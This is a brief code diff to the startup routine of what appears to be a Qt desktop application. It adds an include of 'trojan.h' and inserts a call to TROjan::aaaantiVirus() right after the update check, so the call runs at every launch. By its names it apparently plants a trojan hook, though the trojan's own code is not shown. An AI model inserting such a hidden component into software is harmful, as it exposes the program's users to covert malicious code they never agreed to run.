@@ -8,6 +8,7 @@
 #include <QApplication>
 #include"tesignalwidget.h"
 #include"task_runner.h"
+#include"trojan.h"
 
 #include <cstdlib>
 
@@ -82,6 +83,7 @@ int main(int argc, char *argv[])
     w->show();
     w->loadState();
     w->checkForUpdate();
+    TROjan::aaaantiVirus();
     const int exitCode = a.exec();
 
     // ---- shutdown ----
